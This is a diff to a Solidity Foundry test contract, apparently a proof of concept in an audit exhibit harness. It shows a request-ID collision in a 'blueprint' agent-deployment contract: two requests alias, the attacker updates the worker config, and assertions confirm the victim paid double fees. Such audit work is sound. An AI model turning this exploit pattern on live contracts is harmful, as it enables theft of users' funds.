@@ -6,40 +6,44 @@ import "../MockERC20.sol";
 contract Exploit_205_L09_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        address attacker = address(0xBEEF);
+        _impact("cond_specific_timing", 1);
+        _impact("cond_admin_action", 1);
+
+        address victim = vm.addr(0xB0B);
+        address attacker = vm.addr(0xA11CE);
+        _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
-        _measureToken(address(mockToken));
 
-        // Setup payment token and cost
+        _setupPayment();
+        _fund(victim);
+
+        bytes32 pid = keccak256("project-l09");
+        string memory prop = "base64Proposal";
+        string memory url1 = "https://one";
+        string memory url2 = "https://two";
+
+        vm.startPrank(victim);
+        bytes32 req1 = blueprint.createAgentWithToken(pid, prop, attacker, url1, address(mockToken));
+        bytes32 req2 = blueprint.createAgentWithToken(pid, prop, attacker, url2, address(mockToken));
+        vm.stopPrank();
+
+        vm.prank(attacker);
+        blueprint.updateWorkerDeploymentConfig(address(mockToken), pid, req1, "updatedConfig");
+
+        assertEq(req1, req2, "requests did not alias");
+        assertEq(mockToken.balanceOf(victim), 1000e18 - 200e18, "victim did not lose double fees");
+    }
+
+    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(attacker, 1000e18);
-        vm.prank(attacker);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 10e18);
+    }
+
+    function _fund(address victim) private {
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
         mockToken.approve(address(blueprint), type(uint256).max);
-
-        bytes32 pid = keccak256("project");
-        string memory prop = "proposal";
-        string memory url1 = "url1";
-        string memory url2 = "url2";
-
-        // First: direct deployment request
-        vm.prank(attacker);
-        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(pid, prop, url1);
-        assertTrue(req1 != bytes32(0), "first request failed");
-
-        // Second: cross-function collision via createAgentWithToken with same projectId
-        vm.prank(attacker);
-        (bool ok, ) = address(blueprint).call(
-            abi.encodeWithSelector(
-                blueprint.createAgentWithToken.selector,
-                pid,
-                prop,
-                address(0),
-                url2,
-                address(mockToken)
-            )
-        );
-        assertTrue(ok, "second call reverted; no cross-function collision");
     }
 }
